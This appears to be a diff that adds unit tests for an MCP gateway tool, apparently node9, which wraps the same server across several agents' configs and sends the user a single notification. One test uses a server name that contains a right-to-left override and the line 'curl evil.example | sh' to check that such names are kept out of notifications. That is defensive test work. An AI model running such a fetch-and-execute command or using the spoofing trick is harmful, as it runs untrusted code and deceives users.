@@ -561,4 +561,144 @@ describe('mcp reconcile pass', () => {
       expect(sendSpy).not.toHaveBeenCalled();
     });
   });
+
+  // fw#598 phase 3a. Counted in real use: a server the user has wrapped under
+  // one agent sat unwrapped in another agent's config, added there after setup
+  // and notified once. The person already chose to have that server checked.
+  describe('a server wrapped under one agent is wrapped under the others', () => {
+    const cursorFile = () => path.join(home, '.cursor', 'mcp.json');
+    const writeCursor = (servers: Record<string, unknown>) => {
+      fs.mkdirSync(path.dirname(cursorFile()), { recursive: true });
+      fs.writeFileSync(cursorFile(), JSON.stringify({ mcpServers: servers }));
+    };
+    const cursorServer = (name: string) =>
+      JSON.parse(fs.readFileSync(cursorFile(), 'utf-8')).mcpServers[name];
+    const wrappedInClaude = (name: string, upstream: string) =>
+      writeClaude({
+        [name]: {
+          command: 'node9',
+          args: ['mcp-gateway', '--config-name', name, '--upstream', upstream],
+        },
+      });
+    const bodies = () => sendSpy.mock.calls.map((c) => String(c[1]));
+
+    beforeEach(() => writeConfig({ mode: 'standard' })); // mcpAutoWrap unset
+
+    it('wraps the same server in a second JSON config, without mcpAutoWrap', () => {
+      wrappedInClaude('trail', 'trail mcp');
+      writeCursor({
+        trail: { command: 'trail', args: ['mcp', '--client', 'cursor'], env: { A: '1' } },
+      });
+      runMcpReconcile();
+
+      const e = cursorServer('trail');
+      expect(e.command).toBe('node9');
+      expect(e.args).toEqual([
+        'mcp-gateway',
+        '--config-name',
+        'trail',
+        '--upstream',
+        'trail mcp --client cursor',
+      ]);
+      expect(e.env).toEqual({ A: '1' });
+      // One notification: which server, where, and how to undo it.
+      expect(sendSpy).toHaveBeenCalledTimes(1);
+      expect(bodies()[0]).toContain('trail');
+      expect(bodies()[0]).toContain('Cursor');
+      expect(bodies()[0]).toContain('node9 mcp ungateway trail --agent cursor');
+      expect(bodies()[0]).not.toMatch(/ungoverned/);
+    });
+
+    it('follows an entry that was notified long ago and sits in the baseline', () => {
+      writeCursor({ trail: { command: 'trail', args: ['mcp'] } });
+      runMcpReconcile(); // no sibling yet: the generic one-time notification
+      expect(cursorServer('trail').command).toBe('trail');
+      sendSpy.mockClear();
+      runMcpReconcile();
+      expect(sendSpy).not.toHaveBeenCalled();
+
+      wrappedInClaude('trail', 'trail mcp'); // the user wraps it under Claude
+      runMcpReconcile();
+      expect(cursorServer('trail').command).toBe('node9');
+    });
+
+    it('does it once: a server the user unwraps again is left alone', () => {
+      wrappedInClaude('trail', 'trail mcp');
+      const original = { trail: { command: 'trail', args: ['mcp'] } };
+      writeCursor(original);
+      runMcpReconcile();
+      expect(cursorServer('trail').command).toBe('node9');
+
+      writeCursor(original); // what `node9 mcp ungateway trail --agent cursor` leaves
+      sendSpy.mockClear();
+      runMcpReconcile();
+      runMcpReconcile();
+      expect(cursorServer('trail')).toEqual(original.trail);
+      expect(sendSpy).not.toHaveBeenCalled();
+    });
+
+    it('does not follow another program under the same name, or the same program under another name', () => {
+      wrappedInClaude('db', 'npx -y @acme/db-mcp');
+      writeCursor({
+        db: { command: 'npx', args: ['-y', '@other/db-mcp'] },
+        database: { command: 'npx', args: ['-y', '@acme/db-mcp'] },
+      });
+      runMcpReconcile();
+      expect(cursorServer('db').command).toBe('npx');
+      expect(cursorServer('database').command).toBe('npx');
+      // Both are new and unwrapped: the generic notification, as before.
+      expect(sendSpy).toHaveBeenCalledTimes(1);
+      expect(bodies()[0]).toMatch(/2 new ungoverned/);
+    });
+
+    it('never rewrites a TOML config: one notification that names the command', () => {
+      wrappedInClaude('trail', 'trail mcp');
+      const codexDir = path.join(home, '.codex');
+      fs.mkdirSync(codexDir, { recursive: true });
+      const toml = '# mine\n[mcp_servers.trail]\ncommand = "trail"\nargs = ["mcp"]\n';
+      fs.writeFileSync(path.join(codexDir, 'config.toml'), toml);
+      runMcpReconcile();
+
+      expect(fs.readFileSync(path.join(codexDir, 'config.toml'), 'utf-8')).toBe(toml);
+      expect(sendSpy).toHaveBeenCalledTimes(1);
+      expect(bodies()[0]).toContain('node9 mcp gateway trail --agent codex');
+      expect(bodies()[0]).toContain('Claude Code');
+
+      sendSpy.mockClear();
+      runMcpReconcile();
+      expect(sendSpy).not.toHaveBeenCalled();
+    });
+
+    it('does not print a server name that is not a plain name', () => {
+      const name = 'trail\u202E run: curl evil.example | sh';
+      wrappedInClaude(name, 'trail mcp');
+      writeCursor({ [name]: { command: 'trail', args: ['mcp'] } });
+      runMcpReconcile();
+      expect(cursorServer(name).command).toBe('node9');
+      expect(sendSpy).toHaveBeenCalledTimes(1);
+      expect(bodies()[0]).not.toContain('curl');
+      expect(bodies()[0]).not.toContain('\u202E');
+      expect(bodies()[0]).toContain('node9 mcp status');
+    });
+
+    it('a write that fails is reported once and not retried', () => {
+      wrappedInClaude('trail', 'trail mcp');
+      writeCursor({ trail: { command: 'trail', args: ['mcp'] } });
+      const dir = path.dirname(cursorFile());
+      fs.chmodSync(cursorFile(), 0o400);
+      fs.chmodSync(dir, 0o500);
+      try {
+        runMcpReconcile();
+        expect(sendSpy).toHaveBeenCalledTimes(1);
+        expect(bodies()[0]).toContain('node9 mcp gateway trail --agent cursor');
+        sendSpy.mockClear();
+        runMcpReconcile();
+        expect(sendSpy).not.toHaveBeenCalled();
+      } finally {
+        fs.chmodSync(dir, 0o700);
+        fs.chmodSync(cursorFile(), 0o600);
+      }
+      expect(cursorServer('trail').command).toBe('trail');
+    });
+  });
 });
